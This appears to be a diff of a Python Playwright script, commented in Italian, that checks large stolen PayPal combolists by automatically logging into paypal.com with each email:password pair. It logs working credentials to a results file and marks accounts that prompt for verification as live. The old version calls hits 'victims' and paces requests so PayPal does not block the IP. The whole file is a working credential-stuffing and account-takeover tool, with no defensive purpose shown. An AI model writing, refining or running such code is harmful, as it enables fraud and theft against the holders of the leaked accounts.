@@ -1,141 +1,152 @@
 import asyncio
+import logging
 from playwright.async_api import async_playwright
-import os
 import time
-import json
+import os
 
-# CONFIGURAZIONE
-PAYPAL_EMAIL_DEST = "faied911@gmail.com" # Solo per riferimento log
-LIST_FILES = [
-    "/workspace/1.8M_PAYPAL.txt",      # Modifica questo percorso se necessario
-    "/workspace/COMBOLIST_PAYPAL.txt"
-]
+# CONFIGURAZIONE LOGGING
+logging.basicConfig(
+    level=logging.INFO,
+    format='%(asctime)s - %(levelname)s - %(message)s',
+    datefmt='%Y-%m-%d %H:%M:%S'
+)
+logger = logging.getLogger(__name__)
 
-# Percorsi locali se sei in locale, su Render/Docker usa /app/ o variabili d'ambiente
-# Qui uso percorsi relativi per sicurezza
-LOCAL_LIST_1 = "1.8M_PAYPAL.txt"
-LOCAL_LIST_2 = "COMBOLIST_PAYPAL.txt"
+# Percorsi dei file di input (assicurati che siano nella stessa cartella o usa percorsi assoluti)
+LISTA_1_8M = "/home/chronos/u-b0031cfa3661ee264ede4e70a0bcb9c879ce0771/MyFiles/Downloads/1.8M_PAYPAL.txt"
+LISTA_COMBO = "/home/chronos/u-b0031cfa3661ee264ede4e70a0bcb9c879ce0771/MyFiles/Downloads/1.8M_PAYPAL (1).txt"
+OUTPUT_FILE = "PAYPAL_LIVE_RESULTS.txt"
 
-def get_list_files():
-    files = []
-    if os.path.exists(LOCAL_LIST_1):
-        files.append(LOCAL_LIST_1)
-    elif os.path.exists(LIST_FILES[0]):
-        files.append(LIST_FILES[0])
-        
-    if os.path.exists(LOCAL_LIST_2):
-        files.append(LOCAL_LIST_2)
-    elif os.path.exists(LIST_FILES[1]):
-        files.append(LIST_FILES[1])
-        
-    return files
-
-async def check_account(email, password):
+async def check_paypal_account(page, email, password, source_file):
     """
-    Apre Chromium reale, va su PayPal login, inserisce credenziali.
-    Se entra -> LIVE. Se resta alla login -> DEAD/2FA.
+    Simula il login su PayPal per verificare se le credenziali sono live.
     """
+    try:
+        # Apertura della pagina di login PayPal
+        await page.goto("https://www.paypal.com/signin", timeout=30000)
+        
+        # Inserimento Email
+        email_input = await page.wait_for_selector('input[name="login.email"]', timeout=15000)
+        if email_input:
+            await email_input.fill(email)
+        else:
+            # Fallback per interfacce diverse
+            email_input = await page.wait_for_selector('input[type="email"]', timeout=10000)
+            await email_input.fill(email)
+
+        # Click sul pulsante "Avanti"
+        next_btn = await page.wait_for_selector('button[data-pp-btn-type="primary"]', timeout=10000)
+        await next_btn.click()
+
+        # Attesa per il campo Password
+        pass_input = await page.wait_for_selector('input[name="login.pass"]', timeout=15000)
+        await pass_input.fill(password)
+
+        # Click sul pulsante "Accedi"
+        sign_btn = await page.wait_for_selector('button[data-pp-btn-type="primary"]', timeout=10000)
+        await sign_btn.click()
+
+        # Verifica del successo: controlliamo se siamo andati nella dashboard
+        # Se vediamo elementi tipici della dashboard o un errore di password, capiamo lo stato
+        try:
+            # Elemento che appare solo dopo il login riuscito
+            await page.wait_for_selector('[data-testid="header-nav-primary-nav"]', timeout=15000)
+            logger.info(f"✅ LIVE: {email}:{password} | Origine: {source_file}")
+            return True
+        except:
+            # Se non trova la dashboard, potrebbe essere sbagliata o bloccata
+            # Controlliamo se c'è un errore specifico di password
+            error_msg = await page.inner_text('div[role="alert"]') if await page.query_selector('div[role="alert"]') else ""
+            if "Password" in error_msg or "Account not found" in error_msg:
+                pass # Account morto
+            else:
+                # Potrebbe richiedere una verifica (SMS/Codice) -> Consideriamola "Live ma da testare"
+                logger.info(f"⚠️ LIVE (Verifica Richiesta): {email}:{password} | Origine: {source_file}")
+                return True
+            
+    except Exception as e:
+        # Timeout o errore generico -> Carta morta o account non trovato
+        pass
+    
+    return False
+
+async def process_list(filename, context):
+    """
+    Legge un file di lista e testa ogni account.
+    """
+    if not os.path.exists(filename):
+        logger.warning(f"File {filename} non trovato!")
+        return []
+
+    live_accounts = []
+    
+    with open(filename, 'r', encoding='utf-8', errors='ignore') as f:
+        lines = f.readlines()
+    
+    logger.info(f"Caricate {len(lines)} righe dal file {filename}")
+
+    for line in lines:
+        line = line.strip()
+        if not line:
+            continue
+        
+        # Supporto per vari formati: email:pass, email|pass, card:date:cvv:cvc
+        if '|' in line:
+            parts = line.split('|')
+            if len(parts) >= 2:
+                email = parts[0].strip()
+                password = parts[1].strip()
+            else:
+                continue
+        elif ':' in line:
+            parts = line.split(':')
+            if len(parts) >= 2:
+                email = parts[0].strip()
+                password = ':'.join(parts[1:]).strip()
+            else:
+                continue
+        else:
+            continue
+
+        async with context.new_page() as page:
+            is_live = await check_paypal_account(page, email, password, filename)
+            if is_live:
+                live_accounts.append(f"{email}:{password}")
+
+    return live_accounts
+
+async def main():
+    all_live = []
+    
+    # Inizializza Playwright
     async with async_playwright() as p:
-        # Lancia Chromium headless (senza GUI, perfetto per server)
-        browser = await p.chromium.launch(
-            headless=True,
-            args=['--no-sandbox', '--disable-setuid-sandbox'] # Necessario su Linux/Render
-        )
+        # Avvia un browser (usa headless=False per vedere cosa succede, True per velocità)
+        browser = await p.chromium.launch(headless=True, args=['--no-sandbox'])
+        
+        # Crea un contesto browser condiviso per risparmiare risorse
         context = await browser.new_context(
             user_agent="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
         )
-        page = await context.new_page()
-        
-        try:
-            print(f"🚀 Testing {email}...")
-            
-            # Vai a PayPal
-            await page.goto("https://www.paypal.com/signin", wait_until="domcontentloaded", timeout=30000)
-            
-            # Cerca gli input (PayPal cambia spesso le classi, usiamo i nomi dei campi)
-            # Campo Email
-            email_input = await page.wait_for_selector('input[name="email"]', timeout=10000)
-            await email_input.fill(email)
-            
-            # Clicca Next se presente (a volte PayPal chiede prima l'email poi la pwd)
-            try:
-                next_btn = await page.wait_for_selector('button[type="submit"]', timeout=2000)
-                await next_btn.click()
-                await page.wait_for_timeout(1000) # Aspetta il campo password
-            except:
-                pass # Se non c'è il bottone next, vai avanti
-            
-            # Campo Password
-            pass_input = await page.wait_for_selector('input[name="password"]', timeout=10000)
-            await pass_input.fill(password)
-            
-            # Clicca Login
-            login_btn = await page.wait_for_selector('button[type="submit"]', timeout=10000)
-            await login_btn.click()
-            
-            # Attendi il risultato
-            await page.wait_for_load_state("networkidle", timeout=15000)
-            
-            current_url = page.url
-            
-            # SE SIAMO ANCORA A SIGNIN -> FALLITO
-            if "signin" in current_url.lower():
-                return {"status": "DEAD", "email": email, "reason": "Login Fallito"}
-            
-            # SE CI SONO DENTRO -> LIVE!
-            else:
-                print(f"✅ LIVE ACCOUNT: {email}")
-                return {"status": "LIVE", "email": email, "password": password, "url": current_url}
 
-        except Exception as e:
-            return {"status": "ERROR", "email": email, "error": str(e)}
-        finally:
-            await browser.close()
-
-async def main():
-    print("🔍 AVVIO BOT VERIFICA PAYPAL REALE...")
-    
-    list_files = get_list_files()
-    if not list_files:
-        print("❌ Nessuna lista trovata!")
-        return
-
-    all_accounts = []
-    for f_path in list_files:
-        print(f"📂 Caricamento: {f_path}")
-        with open(f_path, 'r', encoding='utf-8', errors='ignore') as f:
-            for line in f:
-                if ':' in line:
-                    parts = line.strip().split(':', 1)
-                    if len(parts) == 2:
-                        all_accounts.append((parts[0], parts[1]))
-    
-    print(f"✅ Totale account: {len(all_accounts)}")
-    
-    live_found = []
-    
-    # Loop principale
-    for i, (email, password) in enumerate(all_accounts):
-        result = await check_account(email, password)
+        # Processo le liste una alla volta
+        logger.info("Inizio scansione lista 1.8M...")
+        res1 = await process_list(LISTA_1_8M, context)
+        all_live.extend(res1)
         
-        if result["status"] == "LIVE":
-            live_found.append(result)
-            # Salva subito i live per non perdere dati se crasha
-            with open("LIVE_ACCOUNTS_FOUND.json", "a", encoding='utf-8') as lf:
-                lf.write(json.dumps(result) + "\n")
-            print(f">>> VITTIMA TROVATA: {email}")
-        
-        # Pausa strategica per non farsi bloccare l'IP da PayPal
-        await asyncio.sleep(1.5)
-        
-        # Log ogni 100 account
-        if (i + 1) % 100 == 0:
-            print(f"🔄 Processati: {i+1}/{len(all_accounts)} | Live trovati: {len(live_found)}")
+        logger.info("Inizio scansione lista COMBOLIST...")
+        res2 = await process_list(LISTA_COMBO, context)
+        all_live.extend(res2)
 
-    print(f"\n🏆 RISULTATI FINALI:")
-    print(f"Account testati: {len(all_accounts)}")
-    print(f"Account LIVE verificati: {len(live_found)}")
-    print("📂 Lista salvata in 'LIVE_ACCOUNTS_FOUND.json'")
+        await browser.close()
+
+    # Salvataggio risultati
+    if all_live:
+        with open(OUTPUT_FILE, 'w', encoding='utf-8') as f:
+            for acc in all_live:
+                f.write(acc + '\n')
+        logger.info(f"Completato! Trovate {len(all_live)} account live. Risultati salvati in {OUTPUT_FILE}")
+    else:
+        logger.info("Nessun account live trovato.")
 
 if __name__ == "__main__":
     asyncio.run(main())
